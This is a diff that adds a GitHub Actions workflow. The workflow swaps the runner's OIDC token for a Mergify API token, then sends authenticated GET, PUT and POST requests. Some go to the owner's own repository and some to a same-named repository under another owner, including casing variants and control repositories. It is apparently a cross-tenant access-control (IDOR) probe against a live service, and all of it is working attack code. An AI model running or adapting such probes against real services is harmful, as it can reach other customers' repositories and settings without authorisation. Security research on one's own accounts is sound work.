@@ -1,0 +1,48 @@
+name: zq-nc
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        run: |
+          IDT=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https://api.mergify.com" | jq -r .value)
+          echo "::add-mask::$IDT"
+          R=$(curl -sS -X POST https://api.mergify.com/v1/ci/oidc/exchange -H "Content-Type: application/json" -d "{\"id_token\":\"$IDT\"}")
+          TOK=$(echo "$R" | jq -r '.token // empty')
+          if [ -n "$TOK" ]; then echo "::add-mask::$TOK"; fi
+          echo "exchange: $(echo "$R" | jq -c 'del(.token)' | head -c 400)"
+          if [ -z "$TOK" ]; then exit 0; fi
+          Z=0000000000000000000000000000000000000000
+          p() {
+            V="${4:-2026-11-16}"
+            if [ -n "$3" ]; then
+              c=$(curl -sS -o b.txt -w '%{http_code}' -X "$1" -H "Authorization: Bearer $TOK" -H "Mergify-Version: $V" -H "Content-Type: application/json" --data "$3" "https://api.mergify.com/v1$2")
+            else
+              c=$(curl -sS -o b.txt -w '%{http_code}' -X "$1" -H "Authorization: Bearer $TOK" -H "Mergify-Version: $V" "https://api.mergify.com/v1$2")
+            fi
+            echo "$1 $2 v=$V -> $c $(head -c 180 b.txt | tr '\n' ' ')"
+          }
+          echo "== own baselines"
+          p GET /repos/robenn044/TRIAGE/queues ""
+          p PUT /repos/robenn044/TRIAGE/commits/$Z/scopes '{"zzinvalid":1}'
+          p PUT /repos/robenn044/TRIAGE/pulls/1/scopes '{"zzinvalid":1}'
+          p POST /ci/robenn044/repositories/TRIAGE/test-session-verdicts '{"zzinvalid":1}'
+          p GET /repos/robenn044/TRIAGE/scheduled_freeze ""
+          echo "== same name, other owner"
+          p GET /repos/robenhoxha21-alt/TRIAGE/queues ""
+          p PUT /repos/robenhoxha21-alt/TRIAGE/commits/$Z/scopes '{"zzinvalid":1}'
+          p PUT /repos/robenhoxha21-alt/TRIAGE/commits/$Z/scopes '{"zzinvalid":1}' 2026-11-20
+          p PUT /repos/robenhoxha21-alt/TRIAGE/pulls/1/scopes '{"zzinvalid":1}'
+          p POST /ci/robenhoxha21-alt/repositories/TRIAGE/test-session-verdicts '{"zzinvalid":1}'
+          p GET /repos/robenhoxha21-alt/TRIAGE/scheduled_freeze ""
+          p GET /orgs/robenhoxha21-alt/repositories/TRIAGE/merge-queue/policies ""
+          p GET /repos/ROBENHOXHA21-ALT/TRIAGE/queues ""
+          p GET /repos/robenhoxha21-alt/triage/queues ""
+          echo "== controls"
+          p GET /repos/robenhoxha21-alt/billing-core/queues ""
+          p GET /repos/robenhoxha21-alt/zq-missing-repo-7/queues ""
+          p GET /repos/robenn044/aera/queues ""
